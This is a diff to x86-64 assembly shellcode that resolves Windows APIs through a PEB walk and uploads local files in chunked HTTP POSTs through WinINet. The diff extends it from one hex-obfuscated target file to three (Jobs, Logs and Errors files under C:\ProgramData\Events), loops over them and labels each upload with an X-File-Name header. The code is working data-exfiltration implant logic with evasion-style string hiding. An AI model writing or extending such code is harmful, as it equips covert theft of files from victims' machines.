@@ -26,8 +26,24 @@ start:
     mov [rbp - 240], rax
     mov rax, 0x00007476652e7362
     mov [rbp - 232], rax
-    lea r8, [rbp - 256]
-    mov [rbp - 288], r8
+    mov rax, 0x72676f72505c3a43
+    mov [rbp - 544], rax
+    mov rax, 0x455c617461446d61
+    mov [rbp - 536], rax
+    mov rax, 0x6f4c5c73746e6576
+    mov [rbp - 528], rax
+    mov rax, 0x00007476652e7367
+    mov [rbp - 520], rax
+    mov rax, 0x72676f72505c3a43
+    mov [rbp - 608], rax
+    mov rax, 0x455c617461446d61
+    mov [rbp - 600], rax
+    mov rax, 0x72455c73746e6576
+    mov [rbp - 592], rax
+    mov rax, 0x7476652e73726f72
+    mov [rbp - 584], rax
+    xor eax, eax
+    mov [rbp - 576], rax
 
 peb_walk:
     mov rcx, 0x60
@@ -142,6 +158,12 @@ alloc_hdr_buf:
     test rax, rax
     jz exfil_done
     mov [rbp - 184], rax
+    xor rax, rax
+    mov [rbp - 288], rax
+    mov [rbp - 768], rax
+    mov [rbp - 776], rax
+    mov [rbp - 784], rax
+    mov [rbp - 792], rax
 
     jmp inet_open
 
@@ -276,6 +298,42 @@ inet_connect:
     lea rcx, [rbp - 704]
     mov edx, 4
     call emit_debug_post
+    xor eax, eax
+    mov [rbp - 784], rax
+    jmp setup_current_target
+
+setup_current_target:
+    mov eax, [rbp - 784]
+    cmp eax, 0
+    je setup_jobs
+    cmp eax, 1
+    je setup_logs
+    cmp eax, 2
+    je setup_errors
+    jmp close_inet_all
+
+setup_jobs:
+    lea rax, [rbp - 256]
+    mov [rbp - 288], rax
+    lea rax, [rbp - 234]
+    mov [rbp - 768], rax
+    mov qword ptr [rbp - 776], 8
+    jmp open_file
+
+setup_logs:
+    lea rax, [rbp - 544]
+    mov [rbp - 288], rax
+    lea rax, [rbp - 522]
+    mov [rbp - 768], rax
+    mov qword ptr [rbp - 776], 8
+    jmp open_file
+
+setup_errors:
+    lea rax, [rbp - 608]
+    mov [rbp - 288], rax
+    lea rax, [rbp - 586]
+    mov [rbp - 768], rax
+    mov qword ptr [rbp - 776], 10
     jmp open_file
 
 chunk_loop:
@@ -296,11 +354,37 @@ chksz:
 
 chunk_maybe_flush:
     cmp dword ptr [rbp - 168], 0x1000
-    jne close_inet_all
+    jne finish_current_file
     mov dword ptr [rbp - 164], 0
     mov dword ptr [rbp - 168], 0
     call build_chunk_headers
     call emit_one_post
+    jmp finish_current_file
+
+finish_current_file:
+    mov rcx, [rbp - 128]
+    test rcx, rcx
+    jz finish_current_file_no_buf
+    xor edx, edx
+    mov r8d, 0x8000
+    sub rsp, 32
+    call [rbp - 56]
+    add rsp, 32
+    xor rax, rax
+    mov [rbp - 128], rax
+finish_current_file_no_buf:
+    mov qword ptr [rbp - 112], -1
+    mov dword ptr [rbp - 116], 0
+    xor rax, rax
+    mov [rbp - 176], rax
+    mov dword ptr [rbp - 160], 0
+    mov dword ptr [rbp - 164], 0
+    mov dword ptr [rbp - 168], 0
+    mov [rbp - 792], rax
+    mov eax, [rbp - 784]
+    inc eax
+    mov [rbp - 784], eax
+    jmp setup_current_target
 
 close_inet_all:
     mov rcx, r15
@@ -351,7 +435,7 @@ report_open_fail:
     mov rcx, [rbp - 472]
     mov rdx, [rbp - 480]
     call emit_debug_post
-    jmp close_inet_all
+    jmp finish_current_file
 
 close_file_bad_size:
     mov rcx, [rbp - 112]
@@ -370,7 +454,7 @@ report_bad_size:
     mov dword ptr [rbp - 168], 3
     call build_chunk_headers
     call emit_one_post
-    jmp close_inet_all
+    jmp finish_current_file
 
 close_file_alloc_fail:
     mov rcx, [rbp - 112]
@@ -389,7 +473,7 @@ report_alloc_fail:
     mov dword ptr [rbp - 168], 3
     call build_chunk_headers
     call emit_one_post
-    jmp close_inet_all
+    jmp finish_current_file
 
 free_close_read_fail:
     mov rcx, [rbp - 128]
@@ -419,7 +503,7 @@ report_read_fail:
     mov dword ptr [rbp - 168], 3
     call build_chunk_headers
     call emit_one_post
-    jmp close_inet_all
+    jmp finish_current_file
 
 free_and_close_file:
     mov rcx, [rbp - 128]
@@ -499,8 +583,16 @@ emit_one_post:
     call [rbp - 104]
     add rsp, 32
     mov rcx, [rbp - 144]
+    mov rax, [rbp - 792]
+    test rax, rax
+    jz emit_one_post_no_headers
+    mov rdx, [rbp - 184]
+    mov r8, rax
+    jmp emit_one_post_headers_ready
+emit_one_post_no_headers:
     xor rdx, rdx
     xor r8, r8
+emit_one_post_headers_ready:
     mov r9, [rbp - 176]
     mov eax, [rbp - 160]
     add r9, rax
@@ -612,49 +704,33 @@ emit_debug_ret:
 
 build_chunk_headers:
     sub rsp, 8
+    xor rax, rax
+    mov [rbp - 792], rax
     mov rdi, [rbp - 184]
-    mov rax, 0x2d746e65746e6f43
-    stosq
-    mov rax, 0x7061203a65707954
-    stosq
-    mov rax, 0x6f69746163696c70
-    stosq
-    mov rax, 0x2d746574636f2f6e
-    stosq
-    mov rax, 0x0a0d6d6165727473
-    stosq
+    test rdi, rdi
+    jz bch_done
+    mov rcx, [rbp - 776]
+    test rcx, rcx
+    jz bch_done
     mov rax, 0x4e2d656c69462d58
     stosq
     mov rax, 0x000000203a656d61
     stosq
-    lea rsi, [rbp - 234]
+    mov rsi, [rbp - 768]
 bch_fn:
-    lodsb
-    test al, al
+    test rcx, rcx
     jz bch_fn_done
-    stosb
+    movsb
+    dec rcx
     jmp bch_fn
 bch_fn_done:
     mov ax, 0x0a0d
     stosw
-    mov rax, 0x2d746e65746e6f43
-    stosq
-    mov rax, 0x203a6874676e654c
-    stosq
-    mov ecx, [rbp - 164]
-    call u32_decimal
-    mov rsi, [rbp - 472]
-    mov rcx, [rbp - 480]
-bch_clen:
-    test rcx, rcx
-    jz bch_clen_done
-    movsb
-    dec rcx
-    jmp bch_clen
-bch_clen_done:
-    mov ax, 0x0a0d
-    stosw
     mov byte ptr [rdi], 0
+    mov rax, rdi
+    sub rax, [rbp - 184]
+    mov [rbp - 792], rax
+bch_done:
     add rsp, 8
     ret
 
